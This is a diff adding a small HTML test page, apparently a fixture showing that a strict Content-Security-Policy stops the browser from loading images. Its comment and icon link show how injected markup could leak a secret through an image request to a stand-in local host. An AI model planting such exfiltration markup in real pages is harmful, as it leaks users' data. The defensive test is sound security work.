@@ -1,0 +1,7 @@
+<!doctype html><html><head>
+<meta http-equiv="Content-Security-Policy" content="default-src 'none'; img-src 'none'; script-src 'unsafe-inline'">
+<title>Locked down</title>
+<!-- What injected markup would add to smuggle data out through an image request.
+     The page's own policy stops the browser from ever requesting it. -->
+<link rel="icon" href="http://127.0.0.1:8765/leak.png?secret=1">
+</head><body>img-src 'none'</body></html>
